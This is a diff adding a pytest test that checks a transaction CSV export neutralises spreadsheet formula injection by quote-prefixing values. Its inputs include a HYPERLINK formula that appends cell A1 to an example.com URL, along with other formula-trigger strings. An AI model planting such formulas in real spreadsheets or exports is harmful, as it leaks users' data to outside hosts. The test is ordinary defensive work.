@@ -116,6 +116,25 @@ class TestExportCSV:
         assert row[4] == "expense"
 
     @pytest.mark.asyncio
+    @pytest.mark.parametrize("text", [
+        '=HYPERLINK("https://example.com/?x="&A1,"Invoice")', "+1+1", "-2+3", "@SUM(A1)", "\t=1+1", " =1+1",
+    ])
+    async def test_text_from_a_document_is_not_a_formula(self, db: AsyncSession, text: str) -> None:
+        user, org_id, prop = await _setup(db)
+        prop.name = text
+        txn = _make_txn(org_id, user.id, prop.id, vendor=text)
+        txn.description = text
+        db.add(txn)
+        await db.commit()
+        ctx = RequestContext(organization_id=org_id, user_id=user.id, org_role=OrgRole.OWNER)
+
+        with patch("app.services.transactions.export_service.AsyncSessionLocal", return_value=db):
+            csv_bytes = await export_service.export_transactions_csv(ctx)
+
+        _, row = csv.reader(io.StringIO(csv_bytes.decode("utf-8"), newline=""))
+        assert [row[1], row[2], row[6]] == [f"'{text}"] * 3
+
+    @pytest.mark.asyncio
     async def test_csv_empty_when_no_transactions(self, db: AsyncSession) -> None:
         user, org_id, prop = await _setup(db)
 
